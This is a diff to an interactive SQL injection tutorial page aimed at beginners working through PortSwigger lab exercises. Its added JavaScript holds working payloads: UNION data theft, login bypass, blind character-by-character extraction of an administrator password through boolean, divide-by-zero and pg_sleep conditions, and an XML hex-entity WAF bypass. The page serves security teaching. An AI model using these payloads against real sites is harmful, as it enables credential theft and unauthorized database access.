+        <span id="qs">0 of 6 answered</span>
+        <button type="button" class="alt" id="qreset" style="display:none;min-height:36px;padding:4px 12px;font-size:13px">Retake quiz</button>
+      </div>
+
+      <h3>The 4-click Burp Suite Repeater workflow</h3>
+      <p>Don’t type payloads blindly in the browser address bar—use Burp Repeater so you can see exact HTTP status codes (<code>200 OK</code> vs <code>500 Error</code>) and tweak payloads in seconds:</p>
+      <div class="card">
+        <div class="flow cols-4">
+          <div class="flow-step"><b>1. Open Browser</b>Proxy &rarr; Intercept &rarr; Open Browser<small>Launches Burp’s pre-wired browser</small></div>
+          <div class="flow-step"><b>2. Click in Shop</b>Visit lab &amp; click a filter or login<small>Captures traffic automatically</small></div>
+          <div class="flow-step"><b>3. Send to Repeater</b>Proxy &rarr; HTTP history &rarr; <kbd>Ctrl+R</kbd><small>Right-click the request &rarr; Repeater</small></div>
+          <div class="flow-step"><b>4. Edit &amp; Send</b>Modify input &amp; click <b>Send</b><small>Watch response &amp; status code</small></div>
+        </div>
+      </div>
+
+      <h3>Set up once</h3>
+      <div class="grid-2">
+        <div class="mini-card"><b>1. Free account</b><p>Sign up at the <a href="https://portswigger.net/web-security" target="_blank" rel="noopener">Web Security Academy</a>.</p></div>
+        <div class="mini-card"><b>2. Burp Suite</b><p>Install the free <a href="https://portswigger.net/burp/communitydownload" target="_blank" rel="noopener">Community Edition</a>. Use its built-in browser + Repeater.</p></div>
+        <div class="mini-card"><b>3. Start a lab</b><p>Click “Access the lab”, read the goal carefully, then test inputs in Repeater. A banner says <b>Solved</b>.</p></div>
+        <div class="mini-card"><b>4. Stuck?</b><p>Read the hint first, check the solution if needed, then reset and solve it yourself.</p></div>
+      </div>
+    </section>
+
+    <!-- STEP 8 -->
+    <section id="s8">
+      <div class="sec-head">
+        <span class="step-pill">Step 8 of 8</span>
+        <h2>Your 18 labs</h2>
+        <p>Keep <a href="https://portswigger.net/web-security/sql-injection/cheat-sheet" target="_blank" rel="noopener">PortSwigger’s SQLi Cheat Sheet</a> open for database syntax, then work through the <a href="https://portswigger.net/web-security/all-labs#sql-injection" target="_blank" rel="noopener">labs</a> in order and tick them off.</p>
       </div>
 
       <div class="card">
@@ -813,14 +993,14 @@ run(query, name)</div>
 <footer>
   <p style="color:var(--tx);font-weight:600">Made by Ashwin Vadakkeel (aka hermit)</p>
   <p><a href="https://in.linkedin.com/in/ashwin-vadakkeel" target="_blank" rel="noopener">Connect on LinkedIn</a></p>
-  <p style="font-size:12.5px">The demos are simplified so beginners can see the idea.</p>
+  <p style="font-size:12.5px">The demos are simplified so beginners can see the idea clearly.</p>
 </footer>
 
 <script>
 const $=s=>document.querySelector(s),$$=s=>[...document.querySelectorAll(s)];
 const esc=s=>String(s).replace(/[&<>"]/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
 const P=[['Gold-plated pen','Gifts',1],['Mug set','Gifts',1],['Dog sweater','Pets',1],['Smart lamp','Tech',1],['Prototype drone','Tech',0],['Cat tree','Pets',1],['Staff gift list','Gifts',0]];
-const U=[['administrator','Adm1n#2026'],['ashwin','H3rm!t#94'],['ajith','Aj!th@77'],['sonu','S0nu#412'],['ashim','Ash!m$09']];
+const U=[['administrator','Adm1n#2026'],['ashwin','H3rm!t#94'],['ajith','Aj!th@77'],['sonu','S0nu#412'],['ashim','Ash!m$09'],['akhil','Akh!l#52'],['hisham','H!$h@m61']];
 
 /* Backend preview helpers */
 function pipe(id,st){
@@ -901,6 +1081,161 @@ $('#flow-card').onkeydown=e=>{
 };
 fl();
 
+/* Step 2: Database Engine Dialect Explorer */
+const DBS={
+  mysql:{
+    cmt:"-- (needs a space after --)  or  #",
+    cmtNote:"In MySQL, '--' without a trailing space causes a syntax error! Always use '-- ' or '#'.",
+    ver:"SELECT @@version",
+    verNote:"Returns version string like '8.0.36-0ubuntu0.22.04.1'.",
+    cat:"SELECT CONCAT('ashwin', ':', 'H3rm!t#94')",
+    catNote:"MySQL uses CONCAT() to join two columns into one string.",
+    tbl:"SELECT table_name FROM information_schema.tables",
+    tblNote:"Lists every table name in the database (used in Lab 5).",
+    col:"SELECT column_name FROM information_schema.columns WHERE table_name = 'users_abcdef'",
+    colNote:"Step 2 of Lab 5: once you find the randomized table name, fetch its column names.",
+    slp:"SELECT SLEEP(10)",
+    slpNote:"Pauses the database for 10 seconds (used in Blind time-delay labs)."
+  },
+  postgres:{
+    cmt:"--",
+    cmtNote:"Double dash works cleanly with or without a trailing space.",
+    ver:"SELECT version()",
+    verNote:"Returns 'PostgreSQL 16.2 on x86_64-pc-linux-gnu...'.",
+    cat:"SELECT 'ashwin' || ':' || 'H3rm!t#94'",
+    catNote:"Uses double pipes (||) to join strings together.",
+    tbl:"SELECT table_name FROM information_schema.tables",
+    tblNote:"Uses standard information_schema just like MySQL and MSSQL.",
+    col:"SELECT column_name FROM information_schema.columns WHERE table_name = 'users_abcdef'",
+    colNote:"Queries information_schema.columns to discover exact column names.",
+    slp:"SELECT pg_sleep(10)",
+    slpNote:"PostgreSQL's built-in sleep function for Blind time-delay labs."
+  },
+  mssql:{
+    cmt:"--",
+    cmtNote:"Double dash comments out the rest of the line.",
+    ver:"SELECT @@version",
+    verNote:"Returns 'Microsoft SQL Server 2022...'.",
+    cat:"SELECT 'ashwin' + ':' + 'H3rm!t#94'",
+    catNote:"Uses the plus sign (+) to join strings together.",
+    tbl:"SELECT table_name FROM information_schema.tables",
+    tblNote:"Uses standard information_schema.tables.",
+    col:"SELECT column_name FROM information_schema.columns WHERE table_name = 'users_abcdef'",
+    colNote:"Uses standard information_schema.columns.",
+    slp:"WAITFOR DELAY '0:0:10'",
+    slpNote:"Pauses execution for 10 seconds in Microsoft SQL Server."
+  },
+  oracle:{
+    cmt:"--",
+    cmtNote:"Special rule: Oracle requires a FROM clause in every SELECT. Use dummy table FROM dual!",
+    ver:"SELECT banner FROM v$version",
+    verNote:"Oracle uses v$version instead of @@version or version().",
+    cat:"SELECT 'ashwin' || ':' || 'H3rm!t#94' FROM dual",
+    catNote:"Uses || for joining strings, plus mandatory FROM dual.",
+    tbl:"SELECT table_name FROM all_tables",
+    tblNote:"Oracle does NOT have information_schema—use all_tables (Lab 6).",
+    col:"SELECT column_name FROM all_tab_columns WHERE table_name = 'USERS_ABCDEF'",
+    colNote:"Oracle uses all_tab_columns (note: Oracle stores names in UPPERCASE).",
+    slp:"dbms_pipe.receive_message(('a'),10)",
+    slpNote:"Triggers a 10-second delay in Oracle databases."
+  },
+  sqlite:{
+    cmt:"--",
+    cmtNote:"Lightweight file-based database common in mobile apps and small web apps.",
+    ver:"SELECT sqlite_version()",
+    verNote:"Returns version number like '3.45.1'.",
+    cat:"SELECT 'ashwin' || ':' || 'H3rm!t#94'",
+    catNote:"Uses double pipes (||) for string concatenation.",
+    tbl:"SELECT name FROM sqlite_master WHERE type='table'",
+    tblNote:"Stores all table schemas inside sqlite_master.",
+    col:"SELECT sql FROM sqlite_master WHERE type='table' AND name='users_abcdef'",
+    colNote:"Returns the full CREATE TABLE statement showing every column name.",
+    slp:"SELECT randomblob(500000000)",
+    slpNote:"SQLite lacks a sleep() command, so heavy blob generation creates a delay."
+  }
+};
+function showDB(k){
+  const d=DBS[k];
+  $('#db-view').innerHTML=
+    '<div class="kv-grid">'+
+      '<div class="kv-box"><small>Comment syntax</small><div class="code-line">'+esc(d.cmt)+'</div><p>'+esc(d.cmtNote)+'</p></div>'+
+      '<div class="kv-box"><small>Check database version</small><div class="code-line">'+esc(d.ver)+'</div><p>'+esc(d.verNote)+'</p></div>'+
+      '<div class="kv-box"><small>Join two values (concatenation)</small><div class="code-line">'+esc(d.cat)+'</div><p>'+esc(d.catNote)+'</p></div>'+
+      '<div class="kv-box"><small>List all table names</small><div class="code-line">'+esc(d.tbl)+'</div><p>'+esc(d.tblNote)+'</p></div>'+
+      '<div class="kv-box"><small>List column names (after finding table)</small><div class="code-line">'+esc(d.col)+'</div><p>'+esc(d.colNote)+'</p></div>'+
+      '<div class="kv-box"><small>Time delay function (Blind SQLi)</small><div class="code-line">'+esc(d.slp)+'</div><p>'+esc(d.slpNote)+'</p></div>'+
+    '</div>';
+}
+$$('#db-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#db-tabs button').forEach(x=>{x.className='alt'});
+  b.className='on';
+  showDB(b.dataset.db);
+});
+showDB('mysql');
+
+/* Step 3: SQL Building Blocks Interactive Explorer */
+let obCol=1;
+function renderOrderDemo(){
+  const err=obCol>3;
+  const cols=['name','category','price'];
+  const sorted=[
+    ['Dog sweater','Pets','$25'],
+    ['Gold-plated pen','Gifts','$40'],
+    ['Mug set','Gifts','$18'],
+    ['Smart lamp','Tech','$65']
+  ].sort((a,b)=>a[obCol-1].localeCompare(b[obCol-1]));
+  $('#ob-out').innerHTML=
+    '<div class="q'+(err?' danger':'')+'"><small>Sorting by column #'+obCol+'</small><span class="kw">SELECT</span> name, category, price <span class="kw">FROM</span> products <span class="kw">ORDER BY</span> <span class="in">'+obCol+'</span></div>'+
+    (err
+      ?'<div class="res bad">Error: Unknown column \'4\' in \'order clause\'. Because 3 worked and 4 crashed, you now know the query selects <b>3 columns</b>!</div>'
+      :'<div class="tw" style="margin-top:12px"><table><tr>'+cols.map((c,i)=>'<th'+(i===obCol-1?' style="color:var(--em)"':'')+'>'+(i+1)+'. '+c+'</th>').join('')+'</tr>'+
+       sorted.map(r=>'<tr>'+r.map(v=>'<td>'+v+'</td>').join('')+'</tr>').join('')+'</table></div>');
+}
+function showTopic(t){
+  const el=$('#sql-topic-view');
+  if(t==='where'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px"><code>SELECT</code> picks <b>which columns</b> you want back; <code>FROM</code> picks the <b>table</b>; <code>WHERE</code> filters <b>which rows</b> match.</p>'+
+      '<div class="q" style="margin-top:0"><small>Fetching only username and password for ashwin</small><span class="kw">SELECT</span> username, password <span class="kw">FROM</span> users <span class="kw">WHERE</span> username = <span class="in">\'ashwin\'</span></div>'+
+      '<div class="res nt" style="margin-bottom:0"><b>Why hackers care:</b> If a page runs <code>SELECT name, price FROM products WHERE id = 5</code>, injecting <code>UNION SELECT username, password FROM users</code> lets you pull data from a <b>completely different table</b>.</div>';
+  }else if(t==='logic'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px"><code>AND</code> requires <b>both</b> sides to be true. <code>OR</code> only needs <b>one</b> side to be true.</p>'+
+      '<div class="split even" style="margin-top:0">'+
+        '<div class="q" style="margin-top:0"><small>Normal check (AND)</small>username = \'admin\' <span class="kw">AND</span> password = \'wrong\'\n<span style="color:var(--mut)">→ TRUE and FALSE =</span> <span style="color:var(--red)">FALSE (blocked)</span></div>'+
+        '<div class="q danger" style="margin-top:0"><small>Injected check (OR)</small>username = \'\' <span class="kw">OR</span> <span class="in">1=1</span> --\n<span style="color:var(--mut)">→ FALSE or TRUE =</span> <span style="color:var(--em)">TRUE (logs in!)</span></div>'+
+      '</div>';
+  }else if(t==='order'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px"><code>ORDER BY 1</code> sorts results by the 1st column. Hackers increase the number until the database throws an error—that reveals <b>how many columns</b> the query has (needed before <code>UNION</code>):</p>'+
+      '<div class="row" id="ob-btns">'+
+        [1,2,3,4].map(n=>'<button type="button" class="'+(n===obCol?'on':'alt')+'" data-c="'+n+'">ORDER BY '+n+'</button>').join('')+
+      '</div>'+
+      '<div id="ob-out"></div>';
+    renderOrderDemo();
+    $$('#ob-btns button').forEach(b=>b.onclick=()=>{
+      obCol=+b.dataset.c;
+      $$('#ob-btns button').forEach(x=>x.className='alt');
+      b.className='on';
+      renderOrderDemo();
+    });
+  }else if(t==='union'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px"><code>UNION</code> glues the results of a second <code>SELECT</code> onto the bottom of the first query. Two strict rules apply:</p>'+
+      '<div class="grid-2" style="margin:10px 0">'+
+        '<div class="mini-card"><b>Rule 1: Same column count</b><p>If the original query returns 2 columns, your <code>UNION SELECT</code> must also have 2 columns.</p></div>'+
+        '<div class="mini-card"><b>Rule 2: Compatible data types</b><p>Each column must match type (e.g., text in a text slot). Use <code>NULL</code> while testing.</p></div>'+
+      '</div>'+
+      '<div class="q" style="margin-top:0"><small>Stealing the users table onto a 2-column product page</small><span class="kw">SELECT</span> name, description <span class="kw">FROM</span> products <span class="kw">WHERE</span> category = \'Gifts\'\n<span class="kw">UNION SELECT</span> <span class="in">username, password FROM users</span> --\'</div>';
+  }
+}
+$$('#sql-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#sql-tabs button').forEach(x=>{x.className='alt'});
+  b.className='on';
+  showTopic(b.dataset.topic);
+});
+showTopic('where');
+
 /* Step 3: SQL category filter */
 function cat(c){
   $('#q1').innerHTML='<small>SQL Query</small><span class="kw">SELECT</span> * <span class="kw">FROM</span> products\n<span class="kw">WHERE</span> category = \'<span class="in">'+esc(c)+'</span>\'\n<span class="kw">AND</span> released = 1';
@@ -961,9 +1296,111 @@ $('#jump-fix').onclick=()=>{
   setTimeout(()=>d.classList.remove('flash'),1200);
 };
 
-/* Step 6: Quiz */
+/* Step 6: Lab Techniques Explorer (Probing, Blind SQLi, XML Encoding) */
+let probeMode='single';
+function renderProbe(){
+  const map={
+    normal:{
+      inp:"Gifts",
+      sql:"WHERE category = '<span class=\"in\">Gifts</span>'",
+      status:"<span class=\"http-code http-200\">200 OK</span> Normal page loads with Gift items."
+    },
+    single:{
+      inp:"Gifts'",
+      sql:"WHERE category = '<span class=\"in\">Gifts'</span>'  <span style=\"color:var(--red)\">← unclosed quote!</span>",
+      status:"<span class=\"http-code http-500\">500 Internal Server Error</span> Syntax broke! A single quote threw an error."
+    },
+    double:{
+      inp:"Gifts''",
+      sql:"WHERE category = '<span class=\"in\">Gifts''</span>'  <span style=\"color:var(--em)\">← escaped quote heals syntax</span>",
+      status:"<span class=\"http-code http-200\">200 OK</span> Error vanished! Because <code>'</code> crashed and <code>''</code> healed it, SQL injection is 100% confirmed."
+    }
+  };
+  const m=map[probeMode];
+  $('#probe-out').innerHTML=
+    '<div class="q'+(probeMode==='single'?' danger':'')+'"><small>Resulting SQL on server</small>SELECT * FROM products '+m.sql+'</div>'+
+    '<div class="res '+(probeMode==='single'?'bad':'ok')+'" style="margin-bottom:0">'+m.status+'</div>';
+}
+function showTech(t){
+  const el=$('#tech-view');
+  if(t==='probe'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px">Before writing a full exploit, test whether an input is injectable by sending a single quote <code>\'</code>, then two single quotes <code>\'\'</code>:</p>'+
+      '<div class="row" id="probe-btns">'+
+        '<button type="button" class="'+(probeMode==='normal'?'on':'alt')+'" data-pm="normal">1. Normal: Gifts</button>'+
+        '<button type="button" class="'+(probeMode==='single'?'on':'alt')+'" data-pm="single">2. Single quote: Gifts\'</button>'+
+        '<button type="button" class="'+(probeMode==='double'?'on':'alt')+'" data-pm="double">3. Double quote: Gifts\'\'</button>'+
+      '</div>'+
+      '<div id="probe-out"></div>';
+    renderProbe();
+    $$('#probe-btns button').forEach(b=>b.onclick=()=>{
+      probeMode=b.dataset.pm;
+      $$('#probe-btns button').forEach(x=>x.className='alt');
+      b.className='on';
+      renderProbe();
+    });
+  }else if(t==='blind'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px">When the page never prints database rows, you extract the administrator password <b>one character at a time</b> using these three SQL patterns (Labs 11–15):</p>'+
+      '<div class="kv-grid" style="margin-top:0">'+
+        '<div class="kv-box"><small>1. Boolean character guessing</small><div class="code-line">\' AND SUBSTRING((SELECT password FROM users WHERE username=\'administrator\'), 1, 1) = \'a\'--</div><p>First check length with <code>LENGTH(password) = 20</code>, then test position 1, 2, 3... If “Welcome back” appears, the letter is right.</p></div>'+
+        '<div class="kv-box"><small>2. Conditional errors (divide by zero)</small><div class="code-line">\' || (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE \'\' END FROM dual)--</div><p>Forces a <code>500 Error</code> via <code>1/0</code> <b>only when the condition is true</b>, letting you read yes/no answers from status codes.</p></div>'+
+      '</div>'+
+      '<div class="q" style="margin-top:10px"><small>3. Time-based conditional delay (when 200 OK never changes)</small>\' || (<span class="kw">SELECT CASE WHEN</span> (username=\'administrator\' <span class="kw">AND</span> <span class="kw">SUBSTRING</span>(password,1,1)=<span class="in">\'a\'</span>) <span class="kw">THEN</span> pg_sleep(10) <span class="kw">ELSE</span> pg_sleep(0) <span class="kw">END FROM</span> users)--</div>';
+  }else if(t==='xml'){
+    el.innerHTML=
+      '<p style="margin-bottom:10px">In <b>Lab 18</b>, a stock-check feature sends XML data, and a Web Application Firewall (WAF) blocks obvious keywords like <code>UNION SELECT</code>. Because XML parsers automatically decode hex entities before passing text to SQL, encoding a single letter slips right past the WAF:</p>'+
+      '<div class="split even" style="margin-top:0">'+
+        '<div class="q danger" style="margin-top:0"><small>Blocked by WAF (raw SQL)</small>&lt;stockCheck&gt;\n  &lt;productId&gt;1&lt;/productId&gt;\n  &lt;storeId&gt;1 <span style="color:var(--red)">UNION SELECT</span> password FROM users&lt;/storeId&gt;\n&lt;/stockCheck&gt;</div>'+
+        '<div class="q" style="margin-top:0"><small>Bypasses WAF (XML hex entity &#x53; = S)</small>&lt;stockCheck&gt;\n  &lt;productId&gt;1&lt;/productId&gt;\n  &lt;storeId&gt;1 <span class="in">&amp;#x55;NION &amp;#x53;ELECT</span> password FROM users&lt;/storeId&gt;\n&lt;/stockCheck&gt;</div>'+
+      '</div>';
+  }
+}
+$$('#tech-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#tech-tabs button').forEach(x=>{x.className='alt'});
+  b.className='on';
+  showTech(b.dataset.tech);
+});
+showTech('probe');
+
+/* Step 6: HTTP Injection Points Explorer */
+const HTTPLOCS={
+  url:{
+    raw:"GET /filter?category=<span class=\"in\">Gifts' OR 1=1--</span> HTTP/1.1\nHost: shop.web-security-academy.net",
+    note:"Most beginner labs put your input right in the URL query string. You can edit it in the browser address bar or Burp Repeater."
+  },
+  post:{
+    raw:"POST /login HTTP/1.1\nHost: shop.web-security-academy.net\nContent-Type: application/x-www-form-urlencoded\n\nusername=<span class=\"in\">administrator'--</span>&password=x",
+    note:"Login forms and search bars often send data in the POST body at the bottom of the HTTP request."
+  },
+  cookie:{
+    raw:"GET / HTTP/1.1\nHost: shop.web-security-academy.net\nCookie: TrackingId=<span class=\"in\">xyz123' AND 1=1--</span>; session=abc987",
+    note:"Websites often query the database using your Cookie value to log analytics. Blind SQLi labs use this exact spot."
+  },
+  encode:{
+    raw:"GET /filter?category=Gifts<span class=\"in\">%27%20UNION%20SELECT%20NULL--</span> HTTP/1.1\n<small style=\"margin-top:8px\">Space = %20 or +   |   ' = %27   |   # = %23   |   &amp; = %26</small>",
+    note:"In URLs and POST bodies, raw spaces or '&' can break the HTTP request. In Burp Repeater, select your payload and press Ctrl+U to URL-encode it."
+  }
+};
+function showHTTP(k){
+  const h=HTTPLOCS[k];
+  $('#http-view').innerHTML=
+    '<div class="q" style="margin-top:0"><small>Raw HTTP Request (in Burp Suite)</small>'+h.raw+'</div>'+
+    '<div class="res nt" style="margin-bottom:0">'+esc(h.note)+'</div>';
+}
+$$('#http-tabs button').forEach(b=>b.onclick=()=>{
+  $$('#http-tabs button').forEach(x=>{x.className='alt'});
+  b.className='on';
+  showHTTP(b.dataset.loc);
+});
+showHTTP('url');
+
+/* Step 7: Quiz */
 const Q=[
-  ['Where does a website store its data?',['In your browser','In the database','On your phone'],1],
+  ['You test \' (500 Error) and then \'\' (200 OK) on a URL parameter. What does that tell you?',['The site is safe','The input is almost certainly vulnerable to SQL injection','The server is offline'],1],
+  ['Why do attackers run ORDER BY 1, 2, 3, 4 before a UNION attack?',['To delete old rows','To count how many columns the query returns','To bypass HTTPS'],1],
+  ['Which database requires FROM dual when selecting a single value (like SELECT \'a\' FROM dual)?',['MySQL','PostgreSQL','Oracle'],2],
+  ['In Blind SQLi, why do payloads use CASE WHEN (condition) THEN 1/0 ELSE \'a\' END?',['To force a 500 error (divide by zero) only when the condition is true','To speed up the database','To rename the table'],0],
   ['What does -- do in SQL?',['Ignores the rest of the line','Deletes a table','Logs you out'],0],
   ['What is the real fix for SQL injection?',['Hiding the login page','Parameterized queries','A longer password'],1]
 ];
@@ -985,7 +1422,7 @@ function buildQuiz(){
       $('#qs').textContent=qa+' of '+Q.length+' answered';
     }else{
       box.className='res '+(qc===Q.length?'ok':'nt')+' quiz-foot';
-      $('#qs').textContent='Score: '+qc+' of '+Q.length+(qc===Q.length?'. You’re ready for the labs.':'. Skim the steps once more, then go on. The labs teach the rest.');
+      $('#qs').textContent='Score: '+qc+' of '+Q.length+(qc===Q.length?'. You’re ready for the labs!':'. Skim the steps once more, then jump into the labs.');
       $('#qreset').style.display='inline-flex';
     }
   }));
@@ -993,7 +1430,7 @@ function buildQuiz(){
 $('#qreset').onclick=buildQuiz;
 buildQuiz();
 
-/* Step 7: Labs checklist */
+/* Step 8: Labs checklist */
 const L=[
   ['Start here',['Retrieve hidden data','Login bypass']],
   ['Find the database type',['Oracle: version','MySQL and Microsoft: version','List tables: non-Oracle','List tables: Oracle']],
